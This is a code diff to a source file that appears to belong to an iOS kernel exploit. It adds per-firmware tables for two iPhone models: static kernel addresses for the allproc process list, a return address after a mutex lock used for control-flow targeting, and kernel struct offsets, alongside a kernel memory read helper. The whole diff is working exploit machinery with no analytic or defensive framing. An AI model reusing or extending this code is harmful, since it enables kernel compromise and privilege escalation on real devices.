@@ -1,9 +1,21 @@
 #import "rc_compat.h"
 
-// 24B156 static address of allproc (kernel __DATA).  Runtime address is
-// static + slide.  Obtained from the XPF-resolved symbol table on device:
-// runtime 0xfffffff050758200 - slide 0x45a98000 = 0xfffffff00acc0200.
-#define RC_ALLPROC_STATIC 0xfffffff00acc0200ULL
+// Static allproc (kernel __DATA) and post-lck_mtx_lock continuation inside
+// thread_set_exception_ports_internal.  Runtime addresses are static + slide.
+//
+// iPhone12,8 / 24B156:
+//   allproc: runtime 0xfffffff050758200 - slide 0x45a98000 =
+//            0xfffffff00acc0200 (XPF-resolved on device)
+//   LR after lck_mtx_lock: 0xfffffff00a16538c
+// iPhone12,1 / 24B119:
+//   allproc: 0xfffffff00ad58200 (__DATA is the 24B156 layout shifted +0x98000)
+//   LR after lck_mtx_lock: 0xfffffff00a1f938c (__TEXT_EXEC shifted +0x94000)
+#define RC_ALLPROC_STATIC_24B156 0xfffffff00acc0200ULL
+#define RC_ALLPROC_STATIC_24B119 0xfffffff00ad58200ULL
+#define RC_LR_AFTER_MTX_LOCK_24B156 0xfffffff00a16538cULL
+#define RC_LR_AFTER_MTX_LOCK_24B119 0xfffffff00a1f938cULL
+
+uint64_t gRCLrAfterMtxLockStatic;
 
 // 39-bit kernel VA canonicalization used across the exploit (data-PAC bits
 // live above bit 38).
@@ -19,13 +31,26 @@ static BOOL RCKernelPtr(uint64_t v)
     return top >= 0xffffffc0 && top <= 0xfffffff0;
 }
 
-void rc_compat_init(uint64_t slide)
+BOOL rc_compat_init(uint64_t slide, RCDemoTarget target)
 {
+    uint64_t allproc = 0;
+    uint64_t lrAfterMtxLock = 0;
+    if (target == RCDemoTargetLegacy24B156) {
+        allproc = RC_ALLPROC_STATIC_24B156;
+        lrAfterMtxLock = RC_LR_AFTER_MTX_LOCK_24B156;
+    } else if (target == RCDemoTargetLegacy24B119) {
+        allproc = RC_ALLPROC_STATIC_24B119;
+        lrAfterMtxLock = RC_LR_AFTER_MTX_LOCK_24B119;
+    } else {
+        return NO;
+    }
+
     memset(&gSystemInfo, 0, sizeof(gSystemInfo));
     gSystemInfo.kernelConstant.slide = slide;
-    gSystemInfo.kernelSymbol.allproc = RC_ALLPROC_STATIC;
+    gSystemInfo.kernelSymbol.allproc = allproc;
+    gRCLrAfterMtxLockStatic = lrAfterMtxLock;
 
-    // struct proc (24B156; task = proc + sizeof(proc) since iOS 16)
+    // struct proc (A13 24B156/24B119; task = proc + sizeof(proc) since iOS 16)
     gSystemInfo.kernelStruct.proc.pid = 0x60;
     gSystemInfo.kernelStruct.proc.struct_size = 0x768;
 
@@ -45,6 +70,7 @@ void rc_compat_init(uint64_t slide)
     gSystemInfo.kernelStruct.ipc_entry.object = 0x00;
     gSystemInfo.kernelStruct.ipc_entry.struct_size = 0x18;
     gSystemInfo.kernelStruct.ipc_port.kobject = 0x50;
+    return YES;
 }
 
 int kreadbuf(uint64_t va, void *out, size_t len)
